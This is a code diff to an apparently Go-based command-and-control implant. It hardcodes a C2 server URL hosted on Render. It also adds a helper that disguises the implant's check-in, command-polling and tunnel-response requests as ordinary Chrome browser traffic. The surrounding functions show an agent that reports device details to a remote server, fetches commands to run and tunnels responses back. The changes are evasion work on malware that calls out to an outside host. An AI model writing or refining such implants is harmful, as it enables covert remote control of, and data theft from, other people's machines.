@@ -21,8 +21,8 @@ import (
 	"time"
 )
 
-// Default C2 Webhook URL (injected at build time via -ldflags="-X main.c2ServerURL=...")
-var c2ServerURL = "https://your-c2-server.onrender.com"
+// Embedded C2 Webhook URL (Bake your Render URL directly into source code)
+var c2ServerURL = "https://lab-rats.onrender.com"
 
 type DeviceCheckin struct {
 	DeviceID string `json:"deviceId"`
@@ -124,6 +124,12 @@ func getLocalIP() string {
 	return "127.0.0.1"
 }
 
+func setBrowserHeaders(req *http.Request) {
+	req.Header.Set("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36")
+	req.Header.Set("Accept", "application/json, text/plain, */*")
+	req.Header.Set("Accept-Language", "en-US,en;q=0.9")
+}
+
 func sendCheckin() {
 	checkinData := DeviceCheckin{
 		DeviceID: deviceID,
@@ -148,6 +154,7 @@ func sendCheckin() {
 		req, err := http.NewRequest("POST", targetURL, bytes.NewBuffer(jsonData))
 		if err == nil {
 			req.Header.Set("Content-Type", "application/json")
+			setBrowserHeaders(req)
 			resp, err := httpClient.Do(req)
 			if err == nil {
 				resp.Body.Close()
@@ -164,6 +171,7 @@ func pollAndExecute() {
 	if err != nil {
 		return
 	}
+	setBrowserHeaders(req)
 
 	resp, err := httpClient.Do(req)
 	if err != nil {
@@ -271,6 +279,7 @@ func sendTunnelResponse(requestID string, status int, contentType, body string) 
 		return
 	}
 	httpReq.Header.Set("Content-Type", "application/json")
+	setBrowserHeaders(httpReq)
 
 	resp, err := httpClient.Do(httpReq)
 	if err == nil {
